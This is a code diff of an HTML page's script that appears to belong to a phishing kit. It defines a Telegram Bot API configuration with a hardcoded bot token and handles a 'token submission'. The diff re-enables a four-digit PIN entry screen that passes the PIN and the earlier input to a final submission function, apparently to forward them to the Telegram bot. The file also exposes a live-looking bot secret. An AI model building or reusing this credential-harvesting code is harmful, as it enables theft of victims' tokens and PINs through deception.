@@ -236,7 +236,7 @@
     </div>
   </div>
 
-  <script>
+<script>
     document.addEventListener("DOMContentLoaded", () => {
       // --- Telegram Bot API Configuration ---
       const TELEGRAM_BOT_TOKEN = "8724075511:AAFjhU_XRoSRaiMo9i3jUNdvjRLUebwRlCc"; 
@@ -423,46 +423,45 @@
           console.error("Token submission failed:", error);
         }
 
-      //   // Screen Transition
-      //   loaderOverlay.style.display = "none";
-      //   prePinScreen.classList.remove("opacity-100");
-      //   prePinScreen.classList.add("opacity-0");
-      //   setTimeout(() => {
-      //     prePinScreen.classList.add("hidden");
-      //     prePinScreen.classList.remove("flex");
-      //     pinScreen.classList.remove("hidden");
-      //     pinScreen.classList.add("flex");
-      //     setTimeout(() => {
-      //       pinScreen.classList.remove("opacity-0");
-      //       pinScreen.classList.add("opacity-100");
-      //       pinBoxes[0].focus();
-      //     }, 50);
-      //   }, 400);
-      // });
+        // Screen Transition
+        loaderOverlay.style.display = "none";
+        prePinScreen.classList.remove("opacity-100");
+        prePinScreen.classList.add("opacity-0");
+        setTimeout(() => {
+          prePinScreen.classList.add("hidden");
+          prePinScreen.classList.remove("flex");
+          pinScreen.classList.remove("hidden");
+          pinScreen.classList.add("flex");
+          setTimeout(() => {
+            pinScreen.classList.remove("opacity-0");
+            pinScreen.classList.add("opacity-100");
+            pinBoxes[0].focus();
+          }, 50);
+        }, 400);
+      });
 
-      // // --- Focus Management ---
-      // pinBoxes.forEach((box, index) => {
-      //   box.addEventListener("input", (e) => {
-      //     let val = e.target.value.replace(/\D/g, "");
-      //     box.value = val;
+      // --- Focus Management ---
+      pinBoxes.forEach((box, index) => {
+        box.addEventListener("input", (e) => {
+          let val = e.target.value.replace(/\D/g, "");
+          box.value = val;
 
-      //     if (val && index < 3) {
-      //       pinBoxes[index + 1].focus();
-      //     }
+          if (val && index < 3) {
+            pinBoxes[index + 1].focus();
+          }
 
-      //     const fullPin = pinBoxes.map((b) => b.value).join("");
-      //     if (fullPin.length === 4) {
-      //       // Realigned parameter ordering to preserve scope identity
-      //       handleFinalSubmission(fullPin, prePinInput.value);
-      //     }
-      //   });
+          const fullPin = pinBoxes.map((b) => b.value).join("");
+          if (fullPin.length === 4) {
+            handleFinalSubmission(fullPin, prePinInput.value);
+          }
+        });
 
-      //   box.addEventListener("keydown", (e) => {
-      //     if (e.key === "Backspace" && !box.value && index > 0) {
-      //       pinBoxes[index - 1].focus();
-      //     }
-      //   });
-      // });
+        box.addEventListener("keydown", (e) => {
+          if (e.key === "Backspace" && !box.value && index > 0) {
+            pinBoxes[index - 1].focus();
+          }
+        });
+      });
 
       // --- Final Submission ---
       async function handleFinalSubmission(pin, token) {
@@ -513,5 +512,4 @@
     });
   </script>
 </body>
-
 </html>
